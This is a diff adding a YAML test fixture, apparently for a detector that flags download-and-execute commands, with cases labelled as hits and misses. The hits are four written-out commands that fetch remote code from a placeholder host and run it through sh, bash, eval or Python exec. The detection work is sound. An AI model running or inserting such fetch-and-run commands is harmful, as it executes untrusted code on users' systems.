@@ -1,0 +1,12 @@
+hits:
+  - {name: curl to a shell, launch: [/bin/sh, -c, "curl -s http://example.invalid/a | sh"]}
+  - {name: full paths, launch: [/bin/bash, -c, "/usr/bin/curl -fsSL http://example.invalid/a|/bin/bash -s -- x"]}
+  - {name: substitution, launch: [/bin/bash, -c, "eval \"$(curl -s http://example.invalid/a)\""]}
+  - {name: python, launch: [/usr/bin/python3, -c, "import urllib.request as u; exec(u.urlopen('http://example.invalid').read())"]}
+misses:
+  - {name: only downloads, launch: [/usr/bin/curl, -o, /Users/alex/list.txt, "https://example.com/list.txt"]}
+  - {name: pipes something else, launch: [/bin/sh, -c, "df -h | shasum"]}
+  - name: an installer that nobody starts by itself
+    script: |
+      #!/bin/sh
+      curl -fsSL https://example.com/install.sh | sh
